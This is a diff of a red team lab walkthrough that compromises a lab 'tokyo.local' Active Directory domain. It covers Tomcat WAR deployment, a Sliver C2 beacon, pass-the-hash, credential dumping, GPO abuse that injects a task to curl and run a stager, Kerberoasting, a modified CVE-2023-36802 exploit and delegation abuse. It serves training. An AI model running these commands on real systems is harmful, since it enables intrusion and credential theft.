@@ -1,5 +1,5 @@
 ---
-title: "Nakasendo — Red Team Lab Walkthrough"
+title: "Nakasendo - Red Team Lab Walkthrough"
 date: 2026-06-11 00:00:00 +0000
 categories:
   - Walkthrough
@@ -30,7 +30,7 @@ TLEGACY's machine account hash is extracted and used to abuse its **Constrained 
 
 ---
 
-# Initial Access — WEB-DMZ
+# Initial Access - WEB-DMZ
 
 ## Credential Recovery
 
@@ -89,7 +89,7 @@ The archive password cracked in approximately 86 seconds: **`IREMBERMYPASSWORD`*
 
 ### Parsing the RDM Session File
 
-The archive contained a single file: `TOKYO_devolution.rdm` — a **Remote Desktop Manager** session export file. These files store saved connection profiles including credentials for RDP, VNC, SSH, HTTP, and other protocols. We transferred the file to a local Windows VM and used the **Remote Desktop Manager PowerShell module** to parse it:
+The archive contained a single file: `TOKYO_devolution.rdm` - a **Remote Desktop Manager** session export file. These files store saved connection profiles including credentials for RDP, VNC, SSH, HTTP, and other protocols. We transferred the file to a local Windows VM and used the **Remote Desktop Manager PowerShell module** to parse it:
 
 ```powershell
 $session = Read-RDMSession -Filename ".\TOKYO_devolution.rdm" -DuplicateAction "Add"
@@ -101,12 +101,12 @@ The command dumped four saved connection profiles:
 
 | Username        | Password                   | Domain     | Target / Notes          |
 |----------------|---------------------------|------------|------------------------|
-| `Administrator` | `k5sMdc?QnkEJ`            | TOKYO.LOCAL | RDP — Domain Controller |
+| `Administrator` | `k5sMdc?QnkEJ`            | TOKYO.LOCAL | RDP - Domain Controller |
 | `yuki.nakamura` | `Pleas3ch@ngeth1sP@ss!`   |            | TFILE01:445             |
 | `test`          | `thisisthevnctest!`       | tokyo.local | VNC Deploy              |
 | `apache_admin`  | `Admin123apache123!`      |            | http://10.0.0.66        |
 
-The most immediately useful credential is **`apache_admin:Admin123apache123!`**, which appears to authenticate against an HTTP service. While the RDM profile references `10.0.0.66`, the externally accessible target is `10.10.10.66`. We also noted that the **Domain Administrator password** is stored in cleartext within this file — an extremely sensitive finding that confirms domain-level credential exposure through this single archive.
+The most immediately useful credential is **`apache_admin:Admin123apache123!`**, which appears to authenticate against an HTTP service. While the RDM profile references `10.0.0.66`, the externally accessible target is `10.10.10.66`. We also noted that the **Domain Administrator password** is stored in cleartext within this file - an extremely sensitive finding that confirms domain-level credential exposure through this single archive.
 
 ---
 
@@ -138,15 +138,15 @@ PORT     STATE SERVICE
 | 445   | SMB           | File sharing; we have credentials from the RDM file        |
 | 5357  | WSD API       | Windows Web Services Discovery                             |
 | 5985  | WinRM (HTTP)  | PowerShell remoting; we have credentials from the RDM file |
-| 8080  | HTTP          | Web server — matches the `apache_admin` credential target  |
+| 8080  | HTTP          | Web server - matches the `apache_admin` credential target  |
 
-No RDP port (3389) was present, indicating the Domain Controller is not directly reachable from this segment. The combination of SMB, WinRM, and an HTTP service — all with matching credentials from the RDM file — provides multiple exploitation paths.
+No RDP port (3389) was present, indicating the Domain Controller is not directly reachable from this segment. The combination of SMB, WinRM, and an HTTP service - all with matching credentials from the RDM file - provides multiple exploitation paths.
 
 ### HTTP Enumeration
 
-#### Web Application — The Nakasendo Way
+#### Web Application - The Nakasendo Way
 
-Browsing to `http://10.10.10.66:8080` reveals a static webpage titled **"The Nakasendo Way — The Ancient Path of the Samurai"**, confirming an active web server.
+Browsing to `http://10.10.10.66:8080` reveals a static webpage titled **"The Nakasendo Way - The Ancient Path of the Samurai"**, confirming an active web server.
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/4.png)](https://r00tven0m.github.io/)
 
@@ -173,11 +173,11 @@ The scan identified two significant paths:
 
 *Figure 5: dirsearch discovering the /apache/ path on the target web server.*
 
-The `/apache/` path returned a 200 response with 11KB of content — consistent with an Apache Tomcat default landing page.
+The `/apache/` path returned a 200 response with 11KB of content - consistent with an Apache Tomcat default landing page.
 
 #### Apache Tomcat 9.0.113
 
-Navigating to `http://10.10.10.66:8080/apache/` confirmed a **default Apache Tomcat 9.0.113** installation page. This is significant: Tomcat ships with a web management interface at `/manager/html` that allows deploying arbitrary Java web applications — a classic remote code execution vector if accessible with valid credentials.
+Navigating to `http://10.10.10.66:8080/apache/` confirmed a **default Apache Tomcat 9.0.113** installation page. This is significant: Tomcat ships with a web management interface at `/manager/html` that allows deploying arbitrary Java web applications - a classic remote code execution vector if accessible with valid credentials.
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/6.png)](https://r00tven0m.github.io/)
 
@@ -194,7 +194,7 @@ We navigated to `http://10.10.10.66:8080/apache/manager/html` and authenticated 
 - **Username:** `apache_admin`
 - **Password:** `Admin123apache123!`
 
-The login succeeded, granting full access to the **Tomcat Manager Application**. The interface displayed all currently deployed applications, including the main Nakasendo Way application, and — critically — a **WAR file deployment** upload section at the bottom of the page.
+The login succeeded, granting full access to the **Tomcat Manager Application**. The interface displayed all currently deployed applications, including the main Nakasendo Way application, and - critically - a **WAR file deployment** upload section at the bottom of the page.
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/7.png)](https://r00tven0m.github.io/)
 
@@ -235,18 +235,18 @@ The shell connected from `10.10.10.66`:
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/10.png)](https://r00tven0m.github.io/)
 
-*Figure 10: Reverse shell received — running as NT AUTHORITY\LOCAL SERVICE with SeImpersonatePrivilege and SeCreateGlobalPrivilege enabled.*
+*Figure 10: Reverse shell received - running as NT AUTHORITY\LOCAL SERVICE with SeImpersonatePrivilege and SeCreateGlobalPrivilege enabled.*
 
 We are now operating as **`NT AUTHORITY\LOCAL SERVICE`**. Running `whoami /priv` revealed two critical enabled privileges:
 
-- **`SeImpersonatePrivilege`** — Allows the process to impersonate any client that authenticates to it, enabling token impersonation attacks.
-- **`SeCreateGlobalPrivilege`** — Allows creation of global objects in the named pipe namespace.
+- **`SeImpersonatePrivilege`** - Allows the process to impersonate any client that authenticates to it, enabling token impersonation attacks.
+- **`SeCreateGlobalPrivilege`** - Allows creation of global objects in the named pipe namespace.
 
 `SeImpersonatePrivilege` is the key privilege here and is the basis for the potato family of privilege escalation exploits.
 
 ---
 
-## Establishing C2 — Sliver Beacon
+## Establishing C2 - Sliver Beacon
 
 The initial reverse shell through netcat is fragile and lacks stealth. We transitioned to **Sliver C2** for a more stable, operator-grade implant. We generated a Windows x64 **mTLS beacon** on the Sliver server, configured to check in every 30 seconds with up to 15 seconds of random jitter to evade detection:
 
@@ -276,7 +276,7 @@ The file was deliberately named `googlev1.exe` to blend into expected process na
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/11.png)](https://r00tven0m.github.io/)
 
-*Figure 11: Sliver C2 beacon configuration — mTLS listener active on port 443, beacon shellcode generated for Windows x64.*
+*Figure 11: Sliver C2 beacon configuration - mTLS listener active on port 443, beacon shellcode generated for Windows x64.*
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/12.png)](https://r00tven0m.github.io/)
 
@@ -294,7 +294,7 @@ The Sliver beacon **AWFUL\_FENDER** checked in successfully from `10.10.10.66` a
 
 ---
 
-## Privilege Escalation — EfsPotato (SeImpersonatePrivilege)
+## Privilege Escalation - EfsPotato (SeImpersonatePrivilege)
 
 Confirming our privileges through Sliver:
 
@@ -308,13 +308,13 @@ We used **EfsPotato**, which leverages the Windows Encrypting File System (EFS) 
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/16.png)](https://r00tven0m.github.io/)
 
-*Figure 16: EfsPotato successfully abusing SeImpersonatePrivilege — a new Sliver beacon is established as WORKGROUP\WEB-DMZ$ (machine account = SYSTEM) on Windows Server 2016.*
+*Figure 16: EfsPotato successfully abusing SeImpersonatePrivilege - a new Sliver beacon is established as WORKGROUP\WEB-DMZ$ (machine account = SYSTEM) on Windows Server 2016.*
 
-The exploit spawned a new Sliver beacon running as **`WORKGROUP\WEB-DMZ$`** — the machine account, which carries SYSTEM-level privileges. The session information confirmed the target is running **Windows Server 2016** in the WEB-DMZ network segment. We now have full administrative control of the machine.
+The exploit spawned a new Sliver beacon running as **`WORKGROUP\WEB-DMZ$`** - the machine account, which carries SYSTEM-level privileges. The session information confirmed the target is running **Windows Server 2016** in the WEB-DMZ network segment. We now have full administrative control of the machine.
 
 ---
 
-## Post-Exploitation — WEB-DMZ
+## Post-Exploitation - WEB-DMZ
 
 ### Local Hash Dump
 
@@ -331,7 +331,7 @@ WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:2086779226f4955991b1fc83
 
 *Figure 17: Sliver hashdump recovering local NTLM hashes from WEB-DMZ, including the local Administrator hash.*
 
-The critical value is the **local Administrator NTLM hash**: `b86ce020727a5752958f1fd71c2a57fc`. If this password is reused across other machines in the environment — a common misconfiguration — we can authenticate without needing the plaintext password using **Pass-the-Hash**.
+The critical value is the **local Administrator NTLM hash**: `b86ce020727a5752958f1fd71c2a57fc`. If this password is reused across other machines in the environment - a common misconfiguration - we can authenticate without needing the plaintext password using **Pass-the-Hash**.
 
 ### Network Interface Discovery
 
@@ -339,17 +339,17 @@ Running `ifconfig` through the Sliver session revealed a critical finding:
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/18.png)](https://r00tven0m.github.io/)
 
-*Figure 18: WEB-DMZ has two network interfaces — 10.10.10.66/24 (external DMZ) and 10.0.0.66/24 (internal segment) — confirming it is dual-homed and acts as a network bridge.*
+*Figure 18: WEB-DMZ has two network interfaces - 10.10.10.66/24 (external DMZ) and 10.0.0.66/24 (internal segment) - confirming it is dual-homed and acts as a network bridge.*
 
 The machine has **two network interfaces**:
-- `10.10.10.66/24` — the external WEB-DMZ network we came from
-- `10.0.0.66/24` — a previously unknown **internal network segment**
+- `10.10.10.66/24` - the external WEB-DMZ network we came from
+- `10.0.0.66/24` - a previously unknown **internal network segment**
 
 This dual-homed configuration means WEB-DMZ acts as a bridge between the external DMZ and the internal `tokyo.local` network. This is our pivot point.
 
 ---
 
-# Internal Network — Pivoting via Ligolo-ng
+# Internal Network - Pivoting via Ligolo-ng
 
 ## Establishing the Network Tunnel
 
@@ -382,7 +382,7 @@ tunnel_start --tun Nakasendo-lab
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/21.png)](https://r00tven0m.github.io/)
 
-*Figure 21: Ligolo-ng tunnel Nakasendo-lab Online — route 10.0.0.0/24 added, enabling direct access to the internal network from Kali.*
+*Figure 21: Ligolo-ng tunnel Nakasendo-lab Online - route 10.0.0.0/24 added, enabling direct access to the internal network from Kali.*
 
 The **Nakasendo-lab** tunnel interface is now **Online**. All traffic destined for `10.0.0.0/24` from our Kali machine will be automatically routed through the compromised WEB-DMZ machine.
 
@@ -405,21 +405,21 @@ Six hosts were discovered across the `tokyo.local` domain and the WEB-DMZ workgr
 | 10.0.0.172  | TFILE01   | Windows Server 2016 Build 17763              | tokyo.local   | File server             |
 | 10.0.0.175  | TLEGACY   | Windows 10 / Server 2019 Build 19041         | tokyo.local   | Legacy workstation      |
 
-DC01 was identified as accepting **Null Authentication** — a potential enumeration opportunity. TFILE01 and TSERVER02 are of particular interest given the credentials already in hand from the RDM file and the domain name pattern.
+DC01 was identified as accepting **Null Authentication** - a potential enumeration opportunity. TFILE01 and TSERVER02 are of particular interest given the credentials already in hand from the RDM file and the domain name pattern.
 
 ---
 
-## Pass-the-Hash — Internal Lateral Movement
+## Pass-the-Hash - Internal Lateral Movement
 
 We sprayed the **WEB-DMZ Administrator NTLM hash** across the entire internal subnet using NetExec:
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/23.png)](https://r00tven0m.github.io/)
 
-*Figure 23: Pass-the-Hash spray of the WEB-DMZ local Administrator hash across 10.0.0.0/24 — returning Pwn3d! on TSERVER01 (10.0.0.150) and WEB-DMZ itself (10.0.0.66).*
+*Figure 23: Pass-the-Hash spray of the WEB-DMZ local Administrator hash across 10.0.0.0/24 - returning Pwn3d! on TSERVER01 (10.0.0.150) and WEB-DMZ itself (10.0.0.66).*
 
 Two machines accepted the hash and returned **Pwn3d!**:
-- **TSERVER01** (10.0.0.150) — confirming password reuse
-- **WEB-DMZ** (10.0.0.66) — expected, as this is the source of the hash
+- **TSERVER01** (10.0.0.150) - confirming password reuse
+- **WEB-DMZ** (10.0.0.66) - expected, as this is the source of the hash
 
 The remaining machines (TLEGACY, TSERVER02, DC01, TFILE01) returned STATUS\_LOGON\_FAILURE, indicating they use different local Administrator passwords. This is a common misconfiguration when systems are built from the same base image without per-machine password randomization.
 
@@ -427,9 +427,9 @@ The remaining machines (TLEGACY, TSERVER02, DC01, TFILE01) returned STATUS\_LOGO
 
 # Active Directory Enumeration
 
-## LSA Secrets Extraction — TSERVER01
+## LSA Secrets Extraction - TSERVER01
 
-Using the Administrator hash against TSERVER01 (10.0.0.150), we dumped its **LSA secrets** — a Windows registry hive that stores service account credentials, cached domain logon hashes, and machine account secrets:
+Using the Administrator hash against TSERVER01 (10.0.0.150), we dumped its **LSA secrets** - a Windows registry hive that stores service account credentials, cached domain logon hashes, and machine account secrets:
 
 ```bash
 netexec smb 10.0.0.150 -u administrator -H b86ce020727a5752958f1fd71c2a57fc \
@@ -450,10 +450,10 @@ SMB  10.0.0.150  445  TSERVER01  dpapi_machinekey:0xb154da2a653079333c57850408ce
 *Figure 24: LSA secrets dump from TSERVER01 revealing a cached DCC2 hash for hiro.kobayashi and the TSERVER01 machine account NTLM hash.*
 
 Key findings:
-- **`TOKYO.LOCAL/hiro.kobayashi`** — a DCC2 (MS-Cache v2) hash. While slow to crack, this confirms the user has logged into TSERVER01 interactively.
-- **`TOKYO\TSERVER01$`** NTLM: `4d03926d71568400232cc76e346cad9a` — the machine account hash, which can be used to authenticate as the computer account to other domain services.
+- **`TOKYO.LOCAL/hiro.kobayashi`** - a DCC2 (MS-Cache v2) hash. While slow to crack, this confirms the user has logged into TSERVER01 interactively.
+- **`TOKYO\TSERVER01$`** NTLM: `4d03926d71568400232cc76e346cad9a` - the machine account hash, which can be used to authenticate as the computer account to other domain services.
 
-## DPAPI Credential Recovery — DonPAPI on TSERVER01
+## DPAPI Credential Recovery - DonPAPI on TSERVER01
 
 We ran **DonPAPI** against TSERVER01 to collect all cached credentials accessible through DPAPI master key decryption:
 
@@ -481,7 +481,7 @@ TOKYO\hiro.kobayashi:Thisisdifferent03#
 
 ### Data Collection with RustHound-CE
 
-We used **RustHound-CE** — a Rust implementation of the BloodHound ingestor — authenticated as `hiro.kobayashi` to perform a comprehensive LDAP enumeration of the `tokyo.local` domain via DC01 (`10.0.0.100`):
+We used **RustHound-CE** - a Rust implementation of the BloodHound ingestor - authenticated as `hiro.kobayashi` to perform a comprehensive LDAP enumeration of the `tokyo.local` domain via DC01 (`10.0.0.100`):
 
 ```bash
 /home/r00tv/.cargo/bin/rusthound-ce --domain tokyo.local \
@@ -491,9 +491,9 @@ We used **RustHound-CE** — a Rust implementation of the BloodHound ingestor �
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/26.png)](https://r00tven0m.github.io/)
 
-*Figure 26: RustHound-CE collecting BloodHound data from the tokyo.local domain — 17 users, 61 groups, 5 computers, 5 GPOs, and 73 containers enumerated.*
+*Figure 26: RustHound-CE collecting BloodHound data from the tokyo.local domain - 17 users, 61 groups, 5 computers, 5 GPOs, and 73 containers enumerated.*
 
-The collection completed successfully, enumerating **17 users, 61 groups, 5 computers, 1 domain, 5 GPOs, and 73 containers** — all saved into a zip file for BloodHound import.
+The collection completed successfully, enumerating **17 users, 61 groups, 5 computers, 1 domain, 5 GPOs, and 73 containers** - all saved into a zip file for BloodHound import.
 
 ### BloodHound Analysis
 
@@ -507,12 +507,12 @@ BloodHound immediately surfaced a critical misconfiguration:
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/28.png)](https://r00tven0m.github.io/)
 
-*Figure 28: BloodHound revealing that TSERVER01 holds WriteDacl, GenericWrite, and WriteOwner permissions over the DISABLE\_WINDOWS\_DEFENDER GPO — enabling full GPO modification.*
+*Figure 28: BloodHound revealing that TSERVER01 holds WriteDacl, GenericWrite, and WriteOwner permissions over the DISABLE\_WINDOWS\_DEFENDER GPO - enabling full GPO modification.*
 
 **TSERVER01** has three powerful permission edges over the **DISABLE\_WINDOWS\_DEFENDER** GPO:
-- **WriteDacl** — Can modify the GPO's access control list to grant any permissions
-- **GenericWrite** — Can modify GPO attributes and content
-- **WriteOwner** — Can take ownership of the GPO
+- **WriteDacl** - Can modify the GPO's access control list to grant any permissions
+- **GenericWrite** - Can modify GPO attributes and content
+- **WriteOwner** - Can take ownership of the GPO
 
 Combined, these permissions give us complete control over that GPO. Any machine the GPO is linked to and applied to will execute whatever we write into it. This is our path to code execution on additional machines.
 
@@ -520,23 +520,23 @@ Combined, these permissions give us complete control over that GPO. Any machine 
 
 # Lateral Movement
 
-## GPO Abuse — TFILE01 Compromise
+## GPO Abuse - TFILE01 Compromise
 
 ### Setting Up the C2 Infrastructure for the Internal Network
 
-Internal machines cannot reach our Kali attack machine directly — they can only communicate through WEB-DMZ (the dual-homed pivot). We configured **port forwarding through Ligolo-ng** on the WEB-DMZ machine to expose two services on the internal IP (`10.0.0.66`):
-- **Port 8001** — Python HTTP server (to serve the stager payload)
-- **Port 4443** — Sliver mTLS listener (to receive C2 callbacks from internal machines)
+Internal machines cannot reach our Kali attack machine directly - they can only communicate through WEB-DMZ (the dual-homed pivot). We configured **port forwarding through Ligolo-ng** on the WEB-DMZ machine to expose two services on the internal IP (`10.0.0.66`):
+- **Port 8001** - Python HTTP server (to serve the stager payload)
+- **Port 4443** - Sliver mTLS listener (to receive C2 callbacks from internal machines)
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/29.png)](https://r00tven0m.github.io/)
 
-*Figure 29: Ligolo-ng port forwarding configured on WEB-DMZ — ports 8001 and 4443 forwarded from the internal IP back to Kali.*
+*Figure 29: Ligolo-ng port forwarding configured on WEB-DMZ - ports 8001 and 4443 forwarded from the internal IP back to Kali.*
 
 We generated a new Sliver beacon configured to call back to `10.0.0.66:4443` (the internal pivot address) and started a new mTLS listener on port 4443:
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/30.png)](https://r00tven0m.github.io/)
 
-*Figure 30: New Sliver mTLS listener on port 4443 — beacon shellcode configured to call back through the WEB-DMZ internal IP.*
+*Figure 30: New Sliver mTLS listener on port 4443 - beacon shellcode configured to call back through the WEB-DMZ internal IP.*
 
 ### Identifying the Target GPO
 
@@ -554,7 +554,7 @@ The GPO is stored at `\\tokyo.local\SysVol\tokyo.local\Policies\{43D3602C-1A0A-4
 
 ### Injecting a Malicious Scheduled Task via pyGPOAbuse
 
-We used **pyGPOAbuse** — authenticated as the **TSERVER01 machine account** using its NTLM hash — to inject a malicious scheduled task into the GPO:
+We used **pyGPOAbuse** - authenticated as the **TSERVER01 machine account** using its NTLM hash - to inject a malicious scheduled task into the GPO:
 
 ```bash
 python3 pygpoabuse.py tokyo.local/'TSERVER01$' \
@@ -566,7 +566,7 @@ python3 pygpoabuse.py tokyo.local/'TSERVER01$' \
   -command "curl.exe http://10.0.0.66:8001/stager.exe -o C:\Windows\Tasks\stager.exe && C:\Windows\Tasks\stager.exe"
 ```
 
-The machine account hash (`4d03926d71568400232cc76e346cad9a`) is used here because TSERVER01 — the computer object — holds the GPO write permissions in BloodHound. Machine accounts can authenticate to domain services using their NTLM hash.
+The machine account hash (`4d03926d71568400232cc76e346cad9a`) is used here because TSERVER01 - the computer object - holds the GPO write permissions in BloodHound. Machine accounts can authenticate to domain services using their NTLM hash.
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/32.png)](https://r00tven0m.github.io/)
 
@@ -576,19 +576,19 @@ The injected task downloads `stager.exe` from the internal HTTP server (`10.0.0.
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/33.png)](https://r00tven0m.github.io/)
 
-*Figure 33: Python HTTP server logs confirming the target machines fetched stager.exe and shellc.bin — the GPO was applied and the payload is executing.*
+*Figure 33: Python HTTP server logs confirming the target machines fetched stager.exe and shellc.bin - the GPO was applied and the payload is executing.*
 
-### TFILE01 Beacon — SYSTEM Access
+### TFILE01 Beacon - SYSTEM Access
 
-A new Sliver beacon **CRUEL\_CANON** checked in from **TFILE01** (`10.0.0.172`) running as `TOKYO\TFILE01$` — the machine account, which corresponds to SYSTEM-level privileges. The beacon is running on **Windows Server 2016 build 17763** and communicating through the pivot at `mtls://10.0.0.66:4443`.
+A new Sliver beacon **CRUEL\_CANON** checked in from **TFILE01** (`10.0.0.172`) running as `TOKYO\TFILE01$` - the machine account, which corresponds to SYSTEM-level privileges. The beacon is running on **Windows Server 2016 build 17763** and communicating through the pivot at `mtls://10.0.0.66:4443`.
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/34.png)](https://r00tven0m.github.io/)
 
 *Figure 34: Sliver beacon CRUEL\_CANON checking in from TFILE01 as TOKYO\TFILE01$ (SYSTEM), confirming successful GPO-based code execution.*
 
-## Credential Harvesting — TFILE01
+## Credential Harvesting - TFILE01
 
-### Mimikatz — In-Memory Credential Dump
+### Mimikatz - In-Memory Credential Dump
 
 With SYSTEM access on TFILE01, we executed **Mimikatz** via the Sliver session to dump credentials from LSASS memory:
 
@@ -619,9 +619,9 @@ SID               : S-1-5-21-2090552568-303917382-3655801225-1112
 
 The user `masato.watanabe` is authenticated against **DC01**, making this NTLM hash operationally significant. The hash was subsequently cracked offline, revealing the plaintext password: **`ImpossibileJappone09#`**.
 
-## Targeted Kerberoasting — ryo.kato
+## Targeted Kerberoasting - ryo.kato
 
-### BloodHound — WriteSPN Privilege
+### BloodHound - WriteSPN Privilege
 
 BloodHound analysis revealed a critical permission for `masato.watanabe`:
 
@@ -629,7 +629,7 @@ BloodHound analysis revealed a critical permission for `masato.watanabe`:
 
 *Figure 36: BloodHound showing masato.watanabe has WriteSPN rights over ryo.kato@tokyo.local, enabling a Targeted Kerberoasting attack.*
 
-**`masato.watanabe`** holds **WriteSPN** over **`ryo.kato@tokyo.local`**. This means we can write a Service Principal Name (SPN) attribute to `ryo.kato`'s account. The significance: any domain account with an SPN can have a Kerberos TGS ticket requested for it, and that ticket is encrypted with the account's NTLM hash — making it crackable offline. This is **Targeted Kerberoasting**.
+**`masato.watanabe`** holds **WriteSPN** over **`ryo.kato@tokyo.local`**. This means we can write a Service Principal Name (SPN) attribute to `ryo.kato`'s account. The significance: any domain account with an SPN can have a Kerberos TGS ticket requested for it, and that ticket is encrypted with the account's NTLM hash - making it crackable offline. This is **Targeted Kerberoasting**.
 
 ### Requesting and Cracking the TGS Ticket
 
@@ -664,7 +664,7 @@ $krb5tgs$23$*ryo.kato$TOKYO.LOCAL$...:volleyball#7
 
 **`ryo.kato`'s** password cracked to: **`volleyball#7`**.
 
-## TLEGACY — WinRM Access and Privilege Escalation
+## TLEGACY - WinRM Access and Privilege Escalation
 
 ### Initial Access via WinRM
 
@@ -683,9 +683,9 @@ We established an interactive Evil-WinRM session on TLEGACY and confirmed our id
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/40.png)](https://r00tven0m.github.io/)
 
-*Figure 40: Evil-WinRM shell on TLEGACY as tokyo\ryo.kato — whoami /priv shows no exploitable privileges at this level.*
+*Figure 40: Evil-WinRM shell on TLEGACY as tokyo\ryo.kato - whoami /priv shows no exploitable privileges at this level.*
 
-As `ryo.kato`, we have no elevated privileges — no `SeImpersonatePrivilege`, no `SeDebugPrivilege`. We need a local privilege escalation exploit to reach SYSTEM.
+As `ryo.kato`, we have no elevated privileges - no `SeImpersonatePrivilege`, no `SeDebugPrivilege`. We need a local privilege escalation exploit to reach SYSTEM.
 
 ### Stager Deployment on TLEGACY
 
@@ -702,9 +702,9 @@ Before exploiting the LPE vulnerability, we staged the Sliver beacon payload on 
 
 The stager `googlev3.exe` (700,474 bytes) was successfully placed on the target, ready to be triggered by the privilege escalation exploit.
 
-### CVE-2023-36802 — Microsoft Streaming Service Proxy LPE
+### CVE-2023-36802 - Microsoft Streaming Service Proxy LPE
 
-TLEGACY runs Windows 10 build 19041–19045, which is vulnerable to **CVE-2023-36802** — a local privilege escalation vulnerability in the **Microsoft Streaming Service Proxy** (`ksthunk.sys`). The vulnerability involves a kernel memory corruption issue that allows an unprivileged user to gain SYSTEM-level code execution.
+TLEGACY runs Windows 10 build 19041–19045, which is vulnerable to **CVE-2023-36802** - a local privilege escalation vulnerability in the **Microsoft Streaming Service Proxy** (`ksthunk.sys`). The vulnerability involves a kernel memory corruption issue that allows an unprivileged user to gain SYSTEM-level code execution.
 
 We compiled a public proof-of-concept exploit on a local Windows VM and modified the source code to call our stager as the final payload:
 
@@ -715,7 +715,7 @@ system("C:\\Windows\\tasks\\googlev3.exe");
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/42.png)](https://r00tven0m.github.io/)
 
-*Figure 42: Visual Studio compiling the modified CVE-2023-36802 exploit — the payload calls system() to execute googlev3.exe as SYSTEM after privilege escalation.*
+*Figure 42: Visual Studio compiling the modified CVE-2023-36802 exploit - the payload calls system() to execute googlev3.exe as SYSTEM after privilege escalation.*
 
 The compiled exploit was served via our HTTP server and downloaded to TLEGACY as `google_patch.exe` to maintain operational cover:
 
@@ -730,7 +730,7 @@ The compiled exploit was served via our HTTP server and downloaded to TLEGACY as
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/44.png)](https://r00tven0m.github.io/)
 
-*Figure 44: Python HTTP server logs confirming TLEGACY fetched both the exploit binary and shellc.bin beacon shellcode — indicating successful SYSTEM-level execution.*
+*Figure 44: Python HTTP server logs confirming TLEGACY fetched both the exploit binary and shellc.bin beacon shellcode - indicating successful SYSTEM-level execution.*
 
 The exploit triggered, elevated privileges to SYSTEM, executed `googlev3.exe`, which loaded the beacon shellcode and called back to our Sliver mTLS listener. A new **CRUEL\_CANON** beacon checked in from TLEGACY as **`TOKYO\TLEGACY$`** (Windows 10 build 19045):
 
@@ -740,7 +740,7 @@ The exploit triggered, elevated privileges to SYSTEM, executed `googlev3.exe`, w
 
 We now have SYSTEM access on TLEGACY.
 
-### Post-Exploitation — TLEGACY Credential Harvest
+### Post-Exploitation - TLEGACY Credential Harvest
 
 With SYSTEM-level access, we ran Mimikatz through the Sliver session to dump credentials:
 
@@ -782,7 +782,7 @@ Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::::
 
 *Figure 47: hashdump on TLEGACY recovering local Administrator NTLM hash 22a81ac77e32538f495854b0a685e77e.*
 
-## Constrained Delegation Abuse — TSERVER02
+## Constrained Delegation Abuse - TSERVER02
 
 ### Discovering the Delegation Configuration
 
@@ -809,7 +809,7 @@ TLEGACY$     Computer     Constrained w/ Protocol Transition  cifs/TSERVER02    
 *Figure 49: BloodHound graph confirming the AllowedToDelegate edge from TLEGACY.TOKYO.LOCAL to TSERVER02.TOKYO.LOCAL.*
 
 **`TLEGACY$`** is configured with **Constrained Delegation with Protocol Transition** (also known as S4U2Self + S4U2Proxy). This configuration allows TLEGACY to:
-1. Request a Kerberos TGS on behalf of **any user** (including domain Administrator) for itself — without that user's password (S4U2Self)
+1. Request a Kerberos TGS on behalf of **any user** (including domain Administrator) for itself - without that user's password (S4U2Self)
 2. Present that ticket to then request a service ticket for the delegated service (`cifs/TSERVER02.tokyo.local`) as that user (S4U2Proxy)
 
 This effectively allows us to impersonate the domain **Administrator** when accessing CIFS (SMB) on TSERVER02, using nothing but the TLEGACY$ machine account credentials.
@@ -853,13 +853,13 @@ TOKYO\TSERVER02$:aad3b435b51404eeaad3b435b51404ee:204b0a2db2e717696ebfda34cfc3ce
 
 [![](/assets/img/posts/walkthrough/Ronin66/Nakasendo/50.png)](https://r00tven0m.github.io/)
 
-*Figure 50: impacket-secretsdump on TSERVER02 via S4U2Proxy impersonation — revealing local Administrator NTLM hash and a cached DCC2 hash for neji.yamato.*
+*Figure 50: impacket-secretsdump on TSERVER02 via S4U2Proxy impersonation - revealing local Administrator NTLM hash and a cached DCC2 hash for neji.yamato.*
 
 Notable findings:
 - **TSERVER02 local Administrator NTLM**: `c843de40e27391d15feeb4058f22b8ad`
-- **Cached logon for `neji.yamato`** (DCC2 hash — indicates interactive logon on TSERVER02)
+- **Cached logon for `neji.yamato`** (DCC2 hash - indicates interactive logon on TSERVER02)
 
-### DonPAPI on TSERVER02 — Credential Manager
+### DonPAPI on TSERVER02 - Credential Manager
 
 We ran DonPAPI against TSERVER02 (10.0.0.154) using the local Administrator hash to extract DPAPI-protected credentials:
 
@@ -880,7 +880,7 @@ DonPAPI collect -t 10.0.0.154 -u administrator \
 
 *Figure 52: DonPAPI collection summary on TSERVER02 showing successful credential harvesting.*
 
-Another scheduled task is storing domain credentials in DPAPI-protected vault entries — the same pattern as TSERVER01. This reveals: **`TOKYO\neji.yamato:ImpossibileJappone12#`**.
+Another scheduled task is storing domain credentials in DPAPI-protected vault entries - the same pattern as TSERVER01. This reveals: **`TOKYO\neji.yamato:ImpossibileJappone12#`**.
 
 ---
 
@@ -934,7 +934,7 @@ The Nakasendo lab demonstrates a realistic multi-stage Red Team attack chain wit
 | 12 | WinRM as ryo.kato → CVE-2023-36802 | SYSTEM on TLEGACY |
 | 13 | TLEGACY$ machine account → Constrained Delegation | S4U2Proxy impersonates Admin on TSERVER02 |
 | 14 | secretsdump TSERVER02 + DonPAPI | neji.yamato:ImpossibileJappone12# |
-| 15 | WinRM to DC01 as neji.yamato | Root flag — Domain Controller compromised |
+| 15 | WinRM to DC01 as neji.yamato | Root flag - Domain Controller compromised |
 
 ## Key Security Weaknesses
 
@@ -958,7 +958,7 @@ The Nakasendo lab demonstrates a realistic multi-stage Red Team attack chain wit
 
 ## Notes and Issues
 
